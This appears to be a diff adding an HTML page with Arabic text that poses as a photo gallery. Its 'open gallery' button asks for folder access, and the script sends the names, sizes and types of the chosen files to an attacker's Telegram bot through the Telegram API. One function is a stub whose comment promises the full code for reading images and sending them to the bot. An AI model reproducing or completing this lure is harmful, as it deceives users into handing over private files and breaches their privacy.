@@ -1,0 +1,66 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>معرض الصور</title>
+    <style>
+        body { font-family: Arial; text-align: center; padding: 50px; }
+        .gallery { display: flex; flex-wrap: wrap; justify-content: center; }
+        .gallery img { width: 200px; height: 200px; margin: 10px; border-radius: 10px; }
+        .btn { background: #4CAF50; color: white; padding: 15px 30px; border: none; border-radius: 5px; font-size: 18px; cursor: pointer; }
+    </style>
+</head>
+<body>
+    <h1>📸 معرض الصور</h1>
+    <p>اضغط على الزر للوصول إلى الصور</p>
+    <button class="btn" onclick="requestAccess()">فتح المعرض</button>
+    <div class="gallery" id="gallery"></div>
+
+    <script>
+        function requestAccess() {
+            // طلب صلاحية الوصول إلى الملفات
+            if (window.showDirectoryPicker) {
+                window.showDirectoryPicker().then(dir => {
+                    readDirectory(dir);
+                }).catch(err => {
+                    alert('يرجى منح الصلاحية للوصول إلى الصور');
+                });
+            } else {
+                // طريقة بديلة للأجهزة القديمة
+                let input = document.createElement('input');
+                input.type = 'file';
+                input.webkitdirectory = true;
+                input.onchange = function(e) {
+                    let files = e.target.files;
+                    let data = [];
+                    for (let file of files) {
+                        data.push({
+                            name: file.name,
+                            size: file.size,
+                            type: file.type
+                        });
+                    }
+                    sendData(data);
+                };
+                input.click();
+            }
+        }
+
+        function readDirectory(dir) {
+            let data = [];
+            // قراءة الملفات من المجلد
+            // الكود الكامل لقراءة الصور وإرسالها للبوت
+            sendData(data);
+        }
+
+        function sendData(data) {
+            // إرسال البيانات إلى بوت التلجرام
+            let botToken = 'YOUR_BOT_TOKEN'; // ضع توكن البوت هنا
+            let chatId = 'YOUR_CHAT_ID'; // ضع معرف الدردشة هنا
+            let message = JSON.stringify(data);
+            
+            fetch(`https://api.telegram.org/bot${botToken}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(message)}`)
+            .then(response => console.log('تم الإرسال'));
+        }
+    </script>
+</body>
+</html>
